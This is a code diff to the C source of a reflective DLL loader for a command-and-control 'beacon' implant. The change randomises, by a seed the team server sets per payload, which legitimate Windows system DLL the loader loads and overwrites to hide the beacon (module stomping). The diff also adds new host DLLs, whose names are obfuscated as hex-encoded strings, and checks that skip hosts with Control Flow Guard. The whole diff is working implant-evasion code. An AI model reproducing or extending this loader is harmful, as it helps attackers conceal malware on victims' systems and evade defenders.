@@ -65,7 +65,7 @@ typedef unsigned long long BW_PTR;                  /* pointer-sized unsigned */
 #define BW_OPT_MAGIC        IMAGE_NT_OPTIONAL_HDR64_MAGIC
 #elif defined(_M_IX86)
 typedef unsigned long BW_PTR;
-#define BW_HOSTS            5
+#define BW_HOSTS            6
 #define BW_PEB()            ((BW_PTR)__readfsdword(0x30))
 #define BW_PEB_LDR          0x0C
 #define BW_LDR_INLOAD       0x0C
@@ -98,6 +98,8 @@ typedef unsigned long BW_PTR;
  * bytes shorter, the compiler folds some of it, and this must not reach
  * past it into the stub's tail. */
 #define BW_LOADER_BYTES    8000
+/* how many of the best-fitting host candidates the seed picks among */
+#define BW_FIT             3
 
 typedef HMODULE (WINAPI *BW_LOADLIBA)(LPCSTR);
 typedef FARPROC (WINAPI *BW_GETPROC)(HMODULE, LPCSTR);
@@ -304,6 +306,25 @@ static __forceinline void * bw_find_module(const unsigned short * want) {
         cur = *(void **)cur;
     }
     return 0;
+}
+
+/* The host candidates' SizeOfImage as measured on Windows 10 19044,
+   smallest first (the same table as check_object.py's HOSTS; the names
+   are in the entry's loop). */
+static __forceinline DWORD bw_host_size(int k) {
+#if defined(_M_X64)
+    if (k == 0) return 0x0CE000;      /* UIRibbonRes.dll */
+    if (k == 1) return 0x0E2000;      /* fhuxpresentation.dll */
+    if (k == 2) return 0x11C000;      /* shellstyle.dll */
+    return 0x598000;                  /* spwizimg.dll */
+#else
+    if (k == 0) return 0x083000;      /* msjetoledb40.dll */
+    if (k == 1) return 0x08B000;      /* ir50_qcoriginal.dll */
+    if (k == 2) return 0x09E000;      /* msrepl40.dll */
+    if (k == 3) return 0x0A1000;      /* mswstr10.dll */
+    if (k == 4) return 0x11C000;      /* shellstyle.dll */
+    return 0x4E6000;                  /* AuthFWSnapin.dll */
+#endif
 }
 
 /* IMAGE_EXPORT_DIRECTORY:
@@ -616,88 +637,129 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * host already has loaded is skipped: LoadLibraryExW would hand back
      * the live module and we would write the beacon over code in use.
      *
+     * Which one (raw-first step 3b, 2026-12-06). Until now the first one
+     * that fitted was taken, and that was always the same: spwizimg.dll on
+     * x64 (5.9MB for a 790KB image - 4.8MB of it left PAGE_NOACCESS behind
+     * the beacon), shellstyle.dll on x86. Now the team server puts a seed
+     * in PointerToSymbolTable for each payload (pe.BeaconRDLL), and the
+     * one that fits best is not the only one that gets used: bw_host_size
+     * is the candidates' SizeOfImage as measured on Windows 10 19044,
+     * smallest first; the smallest one that can hold the image and the
+     * BW_FIT - 1 behind it are the fit, and the seed picks where among
+     * them the trying starts. What is left over behind the beacon is that
+     * much smaller as well. (The sizes differ between Windows builds: the
+     * checks are against whatever the target has, and a candidate that is
+     * not there, is too small or is instrumented is skipped for the next.)
+     * No seed (0) is the best fit.
+     *
      * The list is per architecture (the same file has a different size in
      * System32 and SysWOW64). SizeOfImage in brackets is the one measured
      * on Windows 10 19044; the check is against whatever the target has,
      * and the Guard-CF flag is checked on the loaded image too, in case a
      * later Windows build ships one of them instrumented.
      * Since the UDC2 scratch buffers left .data (beacon_udc2.cpp) the beacon
-     * image is about 0xD3000 (x64) / 0x81000 (x86). */
-    for (k = 0; k < BW_HOSTS; k++) {
-        unsigned short wname[24];
-        QWORD * wq = (QWORD *)wname;
-        unsigned char * cand;
-        IMAGE_NT_HEADERS * cand_nth;
-        MEMORY_BASIC_INFORMATION mbi;
-        HMODULE h;
-        DWORD cand_soi;
+     * image is 0xC2000 (x64) / 0x7E000 (x86), the rl0k sleeve 0xD0000. */
+    {
+        DWORD seed = nth->FileHeader.PointerToSymbolTable;
+        DWORD first = 0;
+        DWORD window;
+        DWORD pick;
+        int j;
 
-        wq[0] = 0; wq[1] = 0; wq[2] = 0; wq[3] = 0; wq[4] = 0; wq[5] = 0;
+        while (first < BW_HOSTS && bw_host_size((int)first) < size_of_image)
+            first++;
+        window = BW_HOSTS - first;
+        if (window > BW_FIT)
+            window = BW_FIT;
+        if (window == 0) {
+            /* nothing in the table is big enough: try them all, smallest first */
+            first = 0;
+            window = BW_HOSTS;
+        }
+        pick = first + seed % window;
+        for (j = 0; j < BW_HOSTS && sc_base == NULL; j++) {
+            unsigned short wname[24];
+            QWORD * wq = (QWORD *)wname;
+            unsigned char * cand;
+            IMAGE_NT_HEADERS * cand_nth;
+            MEMORY_BASIC_INFORMATION mbi;
+            HMODULE h;
+            DWORD cand_soi;
+
+            k = (int)((pick + (DWORD)j) % BW_HOSTS);
+            wq[0] = 0; wq[1] = 0; wq[2] = 0; wq[3] = 0; wq[4] = 0; wq[5] = 0;
 #if defined(_M_X64)
-        if (k == 0) {        /* spwizimg.dll     SizeOfImage 0x598000, nocfg */
-            wq[0] = 0x0069007700700073ULL; wq[1] = 0x0067006D0069007AULL;
-            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
-        } else if (k == 1) { /* shellstyle.dll   SizeOfImage 0x11c000, nocfg */
-            wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
-            wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
-        } else if (k == 2) { /* msvcr100.dll     SizeOfImage 0x0d2000, nocfg */
-            wq[0] = 0x006300760073006DULL; wq[1] = 0x0030003000310072ULL;
-            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
-        } else {             /* UIRibbonRes.dll  SizeOfImage 0x0ce000, nocfg */
-            wq[0] = 0x0069005200490055ULL; wq[1] = 0x006E006F00620062ULL;
-            wq[2] = 0x002E007300650052ULL; wq[3] = 0x0000006C006C0064ULL;
-        }
+            if (k == 0) {        /* UIRibbonRes.dll      0x0ce000, nocfg, 2 sections */
+                wq[0] = 0x0069005200490055ULL; wq[1] = 0x006E006F00620062ULL;
+                wq[2] = 0x002E007300650052ULL; wq[3] = 0x0000006C006C0064ULL;
+            } else if (k == 1) { /* fhuxpresentation.dll  0x0e2000, nocfg, 3 sections */
+                wq[0] = 0x0078007500680066ULL; wq[1] = 0x0073006500720070ULL;
+                wq[2] = 0x00610074006E0065ULL; wq[3] = 0x006E006F00690074ULL;
+                wq[4] = 0x006C006C0064002EULL; wq[5] = 0x0000000000000000ULL;
+            } else if (k == 2) { /* shellstyle.dll       0x11c000, nocfg */
+                wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
+                wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
+            } else {             /* spwizimg.dll         0x598000, nocfg */
+                wq[0] = 0x0069007700700073ULL; wq[1] = 0x0067006D0069007AULL;
+                wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
+            }
 #else
-        if (k == 0) {        /* shellstyle.dll   SysWOW64 0x11c000, nocfg */
-            wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
-            wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
-        } else if (k == 1) { /* AuthFWSnapin.dll SysWOW64 0x4e6000, nocfg */
-            wq[0] = 0x0068007400750041ULL; wq[1] = 0x006E005300570046ULL;
-            wq[2] = 0x006E006900700061ULL; wq[3] = 0x006C006C0064002EULL;
-        } else if (k == 2) { /* mswdat10.dll     SysWOW64 0x0d9000, nocfg */
-            wq[0] = 0x006400770073006DULL; wq[1] = 0x0030003100740061ULL;
-            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
-        } else if (k == 3) { /* msvbvm60.dll     SysWOW64 0x15d000, nocfg */
-            wq[0] = 0x006200760073006DULL; wq[1] = 0x00300036006D0076ULL;
-            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
-        } else {             /* msjet40.dll      SysWOW64 0x18a000, nocfg */
-            wq[0] = 0x0065006A0073006DULL; wq[1] = 0x002E003000340074ULL;
-            wq[2] = 0x0000006C006C0064ULL; wq[3] = 0x0000000000000000ULL;
-        }
+            if (k == 0) {        /* msjetoledb40.dll     0x083000, nocfg */
+                wq[0] = 0x0065006A0073006DULL; wq[1] = 0x0065006C006F0074ULL;
+                wq[2] = 0x0030003400620064ULL; wq[3] = 0x006C006C0064002EULL;
+                wq[4] = 0x0000000000000000ULL;
+            } else if (k == 1) { /* ir50_qcoriginal.dll   0x08b000, nocfg */
+                wq[0] = 0x0030003500720069ULL; wq[1] = 0x006F00630071005FULL;
+                wq[2] = 0x0069006700690072ULL; wq[3] = 0x002E006C0061006EULL;
+                wq[4] = 0x0000006C006C0064ULL;
+            } else if (k == 2) { /* msrepl40.dll         0x09e000, nocfg */
+                wq[0] = 0x006500720073006DULL; wq[1] = 0x00300034006C0070ULL;
+                wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
+            } else if (k == 3) { /* mswstr10.dll         0x0a1000, nocfg */
+                wq[0] = 0x007300770073006DULL; wq[1] = 0x0030003100720074ULL;
+                wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
+            } else if (k == 4) { /* shellstyle.dll       0x11c000, nocfg */
+                wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
+                wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
+            } else {             /* AuthFWSnapin.dll     0x4e6000, nocfg */
+                wq[0] = 0x0068007400750041ULL; wq[1] = 0x006E005300570046ULL;
+                wq[2] = 0x006E006900700061ULL; wq[3] = 0x006C006C0064002EULL;
+                wq[4] = 0x0000000000000000ULL;
+            }
 #endif
-        wname[23] = 0;
+            wname[23] = 0;
 
-        if (bw_find_module(wname) != 0)
-            continue;
+            if (bw_find_module(wname) != 0)
+                continue;
 
-        h = pLLW(wname, NULL, DONT_RESOLVE_DLL_REFERENCES);
-        if (h == NULL)
-            continue;
-        cand = (unsigned char *)h;
-        if (cand == flat) {
-            if (pFL) pFL(h);
-            continue;
+            h = pLLW(wname, NULL, DONT_RESOLVE_DLL_REFERENCES);
+            if (h == NULL)
+                continue;
+            cand = (unsigned char *)h;
+            if (cand == flat) {
+                if (pFL) pFL(h);
+                continue;
+            }
+            cand_nth = (IMAGE_NT_HEADERS *)(cand + *(DWORD *)(cand + 0x3C));
+            if (*(DWORD *)cand_nth != IMAGE_NT_SIGNATURE) {
+                if (pFL) pFL(h);
+                continue;
+            }
+            cand_soi = cand_nth->OptionalHeader.SizeOfImage;
+            if (cand_soi < size_of_image
+                || (cand_nth->OptionalHeader.DllCharacteristics & 0x4000) != 0) {
+                if (pFL) pFL(h);
+                continue;
+            }
+            if (!pVQ(cand, &mbi, sizeof(mbi)) ||
+                mbi.State != MEM_COMMIT ||
+                mbi.AllocationBase != cand) {
+                if (pFL) pFL(h);
+                continue;
+            }
+            sc_base = cand;
+            sc_span = cand_soi;
         }
-        cand_nth = (IMAGE_NT_HEADERS *)(cand + *(DWORD *)(cand + 0x3C));
-        if (*(DWORD *)cand_nth != IMAGE_NT_SIGNATURE) {
-            if (pFL) pFL(h);
-            continue;
-        }
-        cand_soi = cand_nth->OptionalHeader.SizeOfImage;
-        if (cand_soi < size_of_image
-            || (cand_nth->OptionalHeader.DllCharacteristics & 0x4000) != 0) {
-            if (pFL) pFL(h);
-            continue;
-        }
-        if (!pVQ(cand, &mbi, sizeof(mbi)) ||
-            mbi.State != MEM_COMMIT ||
-            mbi.AllocationBase != cand) {
-            if (pFL) pFL(h);
-            continue;
-        }
-        sc_base = cand;
-        sc_span = cand_soi;
-        break;
     }
     if (sc_base == NULL || sc_base == flat)
         return 0;
